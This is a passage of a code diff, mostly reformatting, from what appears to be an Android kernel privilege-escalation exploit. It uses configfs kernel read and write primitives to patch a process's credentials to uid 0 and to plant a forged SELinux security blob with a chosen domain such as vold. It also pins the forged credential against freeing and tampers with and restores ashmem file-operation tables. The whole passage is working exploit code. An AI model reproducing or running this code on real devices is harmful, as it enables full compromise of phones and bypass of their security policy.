-            (int)w, fork_errno, rr_ret, (int)rr.pid, (int)rr.ur_ret,
-            (int)rr.ur_errno);
+    pr_info("fk3: parent_fork=%d(%d) ready=%zd pid=%d unshare=%d(%d)\n", (int)w,
+            fork_errno, rr_ret, (int)rr.pid, (int)rr.ur_ret, (int)rr.ur_errno);
 
     int patched = 0;
     uint64_t readback_uid = 0xdeadbeef;
@@ -1691,16 +1673,14 @@ int try_cfi_stage(void) {
     uintptr_t fobj_p = page_base + 0x2200;
     if (rr_ret == (ssize_t)sizeof(rr) && rr.pid > 0) {
       uint64_t real_jar = 0;
-      configfs_read_once(fd, canon_addr(CRED_JAR_SYM), &real_jar,
-                         sizeof(real_jar));
+      configfs_read_once(fd, canon_addr(CRED_JAR_SYM), &real_jar, sizeof(real_jar));
       uintptr_t fobj = fobj_p;
       configfs_read_once(fd, fobj + CRED_SECURITY_OFF, &orig_sec, sizeof(orig_sec));
       /* The worker has to reach gid 0 through setresgid(), which
        * requires the inherited (shell) security blob again afterwards.  Stash
        * the pre-SVC_SID pointer in our page so the worker can restore it. */
       if (orig_sec && (orig_sec >> 48) == 0xffffULL) {
-        configfs_write_once(fd, page_base + 0x2600, &orig_sec,
-                            sizeof(orig_sec));
+        configfs_write_once(fd, page_base + 0x2600, &orig_sec, sizeof(orig_sec));
         pr_info("gid0: stashed original security=%016llx\n",
                 (unsigned long long)orig_sec);
       }
@@ -1737,8 +1717,8 @@ int try_cfi_stage(void) {
       configfs_read_once(fd, fobj + 0x04, &readback_uid, 8);
       pr_info("fk3: patch uid=%zd/%zd/%zd/%zd userns=%016llx want=%016llx "
               "uidgid_back=%016llx\n",
-              u4, uc, u14, u1c, (unsigned long long)ns_back,
-              (unsigned long long)init_ns, (unsigned long long)readback_uid);
+              u4, uc, u14, u1c, (unsigned long long)ns_back, (unsigned long long)init_ns,
+              (unsigned long long)readback_uid);
       patched = (u4 > 0 && u14 > 0);
     }
     /* Let the worker fork the relay now that fobj carries uid 0; otherwise the
@@ -1752,9 +1732,8 @@ int try_cfi_stage(void) {
       fsync(1);
     }
 
-
     if (svc_mode && patched && pshm) {
-      unsigned svc_sid = 810;   /* u:r:vold:s0: /data dir+file read, exec */
+      unsigned svc_sid = 810; /* u:r:vold:s0: /data dir+file read, exec */
       const char *sv = getenv("SVC_SID");
       if (sv && *sv) {
         svc_sid = (unsigned)strtoul(sv, NULL, 0);
@@ -1764,8 +1743,7 @@ int try_cfi_stage(void) {
        * SIGKILLed by init's adbd cgroup kill, this memory is never freed, so
        * no put_cred_rcu -> security_cred_free -> kfree(page) can happen. */
       uintptr_t scratch = hvc3_scratch(fd);
-      uintptr_t tsec = scratch ? (scratch + SCR_TSEC_OFF)
-                               : (page_base + 0x2400);
+      uintptr_t tsec = scratch ? (scratch + SCR_TSEC_OFF) : (page_base + 0x2400);
       /* SVC_FINAL_INIT=1: keep the fake blob (all u32 = svc_sid) as the final
        * cred->security instead of restoring the inherited shell blob, so the
        * relay/worker stay in that domain.  With svc_sid=73 this yields
@@ -1775,8 +1753,8 @@ int try_cfi_stage(void) {
       int keep_final_sid = env_fi && strcmp(env_fi, "0") != 0;
       /* wait until the worker's shell-SID relay has forked (its creds are a
        * copy taken before we switch fobj->security). */
-      pr_info("rootsvc: relay_ready=%u, installing sid=%u\n",
-              (unsigned)pshm->relay_ready, svc_sid);
+      pr_info("rootsvc: relay_ready=%u, installing sid=%u\n", (unsigned)pshm->relay_ready,
+              svc_sid);
       fsync(1);
       /* Policy facts verified from the shipped CIL:
        *   - init has ZERO (file ... execute_no_trans) allow rules for any type
@@ -1790,8 +1768,8 @@ int try_cfi_stage(void) {
        * via the fake policydb's sym_val_to_name[SYM_TYPES] copy when
        * SVC_CTX_NAME is on (see hvc3_custom_ctx). */
       uint32_t lbs_cred = 0;
-      configfs_read_once(fd, canon_addr(KIMAGE_TEXT_BASE + 0x2621088ULL),
-                         &lbs_cred, sizeof(lbs_cred));
+      configfs_read_once(fd, canon_addr(KIMAGE_TEXT_BASE + 0x2621088ULL), &lbs_cred,
+                         sizeof(lbs_cred));
       if (lbs_cred > 0x28) {
         lbs_cred = 0;
       }
@@ -1801,8 +1779,7 @@ int try_cfi_stage(void) {
       put32(blob, lbs_cred + 4, svc_sid); /* sid      */
       put32(blob, lbs_cred + 8, 0);       /* exec_sid */
       configfs_write_once(fd, tsec, blob, sizeof(blob));
-      pr_info("rootsvc: tsec blob lbs=%u osid/sid=%u exec_sid=0\n",
-              lbs_cred, svc_sid);
+      pr_info("rootsvc: tsec blob lbs=%u osid/sid=%u exec_sid=0\n", lbs_cred, svc_sid);
       fsync(1);
       uint64_t tsp = (uint64_t)tsec;
       configfs_write_once(fd, fobj_p + 0x78, &tsp, sizeof(tsp));
@@ -1810,8 +1787,7 @@ int try_cfi_stage(void) {
        * anything kills this task before that, put_cred() must never reach
        * security_cred_free()/kfree() on our blob. */
       uint32_t immortal = 0x40000000u;
-      ssize_t iw = configfs_write_once(fd, fobj_p, &immortal,
-                                       sizeof(immortal));
+      ssize_t iw = configfs_write_once(fd, fobj_p, &immortal, sizeof(immortal));
       if (iw != (ssize_t)sizeof(immortal) && scratch) {
         /* Cannot pin the cred: fall back to the old held-page blob so kfree
          * would at least hit a page (no better), and keep going. */
@@ -1830,10 +1806,8 @@ int try_cfi_stage(void) {
       struct resolved_sids rs;
       scan_sidtab(fd, &rs);
 
-
       pshm->svc_go = 1;
-      pr_success("rootsvc: service sid=%u installed (uid=0, relay+worker)\n",
-                 svc_sid);
+      pr_success("rootsvc: service sid=%u installed (uid=0, relay+worker)\n", svc_sid);
       fsync(1);
       {
         /* Drive the two-phase cred_jar hand-off. */
@@ -1894,11 +1868,9 @@ int try_cfi_stage(void) {
             }
           }
           pr_info("rootsvc: final security=%s (blob kept=%d, tsec=%016llx)\n",
-                  keep_final_sid
-                      ? (pshm->gid0_rs
-                             ? "real-blob"
-                             : (scratch ? "bss-tsec" : "page-tsec"))
-                      : "orig",
+                  keep_final_sid ? (pshm->gid0_rs ? "real-blob"
+                                                  : (scratch ? "bss-tsec" : "page-tsec"))
+                                 : "orig",
                   keep_final_sid ? 1 : 0, (unsigned long long)tsec);
         }
         for (int t = 0; t < 1200 && !pshm->relay_ready; t++) {
@@ -1906,9 +1878,9 @@ int try_cfi_stage(void) {
         }
         pr_success("rootsvc: ready armed=%d setresgid=%d setgroups=%d recommit=%d "
                    "uid=%u gid=%u relay=%u (stage2 mode, avc path removed)\n",
-                   armed, (int)pshm->gid0_sg, (int)pshm->gid0_gr,
-                   (int)pshm->gid0_rs, (unsigned)pshm->gid0_uid,
-                   (unsigned)pshm->gid0_gid, (unsigned)pshm->relay_ready);
+                   armed, (int)pshm->gid0_sg, (int)pshm->gid0_gr, (int)pshm->gid0_rs,
+                   (unsigned)pshm->gid0_uid, (unsigned)pshm->gid0_gid,
+                   (unsigned)pshm->relay_ready);
         fsync(1);
 
         /* REAL enforcement-layer permissions.  The selinux_pool (policydb,
@@ -1991,12 +1963,9 @@ int try_cfi_stage(void) {
     return 1;
   }
 
-
-
   pr_info("cfi step: pipe/root stage\n");
   int installed = 0;
   pipe_stage_attempts = 0;
-
 
   if (!installed) {
     pr_info("cfi step: root install via configfs primitives\n");
@@ -2025,12 +1994,10 @@ int try_cfi_stage(void) {
   }
 
   uint64_t null_owner = 0;
-  ssize_t owner =
-    configfs_write_once(fd, fake_fops, &null_owner, sizeof(null_owner));
+  ssize_t owner = configfs_write_once(fd, fake_fops, &null_owner, sizeof(null_owner));
   cfi_owner_ret = owner;
   SYSCHK(close(fd));
-  if (owner == (ssize_t)sizeof(null_owner) &&
-      restore == (ssize_t)sizeof(original_fops)) {
+  if (owner == (ssize_t)sizeof(null_owner) && restore == (ssize_t)sizeof(original_fops)) {
     cfi_last_step = 0;
     cfi_last_errno = 0;
     atomic_store(&cfi_stage_done, 1);
@@ -2042,14 +2009,13 @@ int try_cfi_stage(void) {
 
 fail:
   if (cfi_attempts >= CFI_MAX_ATTEMPTS) {
-    pr_warning("cfi: hit CFI_MAX_ATTEMPTS=%d, stopping route\n",
-               CFI_MAX_ATTEMPTS);
+    pr_warning("cfi: hit CFI_MAX_ATTEMPTS=%d, stopping route\n", CFI_MAX_ATTEMPTS);
     atomic_store(&exploit_abort, 1);
   }
   pr_warning("cfi stage failed step=%d errno=%d dirty=%d can_read_back=%d "
              "write_ret=%zd restore_ret=%zd owner_ret=%zd attempts=%d\n",
-             cfi_last_step, cfi_last_errno, dirty, can_read_back,
-             cfi_write_ret, cfi_restore_ret, cfi_owner_ret, cfi_attempts);
+             cfi_last_step, cfi_last_errno, dirty, can_read_back, cfi_write_ret,
+             cfi_restore_ret, cfi_owner_ret, cfi_attempts);
   /* dirty only tracks THIS stage's write; the exp64 chain already installed
    * fake_fops into ashmem_misc.fops before CFI ever ran (g_exp64_pid set on
    * chain completion).  A step-4 ENOTTY with dirty=0 left the fake table
@@ -2062,8 +2028,8 @@ fail:
      * (stale forged buffer); retry a few times before declaring poison. */
     for (int i = 0; i < 3 && !restore_ok; i++) {
       errno = 0;
-      cfi_restore_ret = configfs_write_once(
-          fd, misc_fops, &original_fops_fail, sizeof(original_fops_fail));
+      cfi_restore_ret = configfs_write_once(fd, misc_fops, &original_fops_fail,
+                                            sizeof(original_fops_fail));
       if (cfi_restore_ret == (ssize_t)sizeof(original_fops_fail)) {
         restore_ok = 1;
       } else {
@@ -2071,8 +2037,8 @@ fail:
       }
     }
     pr_warning("cfi fail-path restore misc_fops=%016zx <- %016llx ret=%zd "
-               "errno=%d ok=%d\n", misc_fops,
-               (unsigned long long)original_fops_fail, cfi_restore_ret, errno,
+               "errno=%d ok=%d\n",
+               misc_fops, (unsigned long long)original_fops_fail, cfi_restore_ret, errno,
                restore_ok);
     if (can_read_back && restore_ok) {
       uint64_t after_fail = 0;
@@ -2088,8 +2054,8 @@ fail:
      * was opened while it was installed: a NULL owner makes try_module_get()
      * a no-op (the old pstore 170s Oops). */
     uint64_t null_owner_fail = 0;
-    cfi_owner_ret = configfs_write_once(
-        fd, fake_fops, &null_owner_fail, sizeof(null_owner_fail));
+    cfi_owner_ret =
+        configfs_write_once(fd, fake_fops, &null_owner_fail, sizeof(null_owner_fail));
   }
   if (!restore_ok) {
     pr_warning("cfi restore failed: misc_fops left patched; no retry this "
